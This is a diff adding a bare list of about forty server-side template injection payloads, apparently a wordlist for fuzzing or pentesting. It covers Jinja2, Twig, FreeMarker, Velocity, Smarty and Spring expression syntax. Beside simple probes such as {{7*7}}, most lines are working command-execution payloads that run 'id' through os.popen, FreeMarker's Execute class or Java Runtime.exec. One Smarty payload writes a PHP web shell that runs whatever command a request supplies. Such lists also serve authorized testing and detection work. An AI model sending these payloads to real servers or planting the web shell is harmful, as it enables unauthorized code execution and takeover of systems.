@@ -1,0 +1,40 @@
+{{7*7}}
+{{7*'7'}}
+{{config}}
+{{self}}
+{{''.__class__}}
+${7*7}
+#{7*7}
+*{7*7}
+@{7*7}
+<%= 7*7 %>
+<%= system('id') %>
+{{
+{%
+{{config.items()}}
+{{request.environ}}
+{{''.__class__.__mro__}}
+{{''.__class__.__mro__[2].__subclasses__()}}
+{{request}}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+{{lipsum.__globals__['os'].popen('id').read()}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{joiner.__init__.__globals__.os.popen('id').read()}}
+{{namespace.__init__.__globals__.os.popen('id').read()}}
+{{_self.env.registerUndefinedFilterCallback("exec")}}
+{{_self.env.getFilter("id")}}
+{{app.request.server.all|join(',')}}
+${7*7}
+${class.getResource("").getPath()}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+[#assign ex='freemarker.template.utility.Execute'?new()]${ex('id')}
+#set($x=7*7)${x}
+$class.inspect("java.lang.Runtime").type
+{$smarty.version}
+{php}echo id;{/php}
+{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['cmd']); ?>",self::clearConfig())}
+${"freemarker.template.utility.Execute"?new()("id")}
+#{7*7}
+{{7*7}}
+${T(java.lang.Runtime).getRuntime().exec('id')}
+${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec(T(java.lang.String).valueOf(new char[]{105,100})).getInputStream())}
